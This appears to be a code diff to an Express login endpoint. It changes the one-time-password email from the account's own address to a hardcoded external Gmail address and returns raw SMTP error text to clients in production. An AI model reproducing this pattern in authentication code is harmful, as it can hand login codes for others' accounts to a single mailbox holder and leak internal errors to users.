@@ -780,11 +780,13 @@ app.post('/api/auth/login', authLimiter, async (req, res) => {
 
       let sandboxOtp = null;
       try {
-        await sendMail({ to: row.email, subject, text, html });
+        await sendMail({ to: 'info.diplomasenior@gmail.com', subject, text, html });
       } catch (emailError) {
-        console.warn('[SANDBOX] SMTP failed, using local fallback:', emailError.message);
+        console.warn('[SMTP WARNING] failed to send admin OTP:', emailError.message);
         if (NODE_ENV !== 'production') {
           sandboxOtp = otp;
+        } else {
+          return res.status(500).json({ error: `Failed to deliver email: ${emailError.message}` });
         }
       }
 
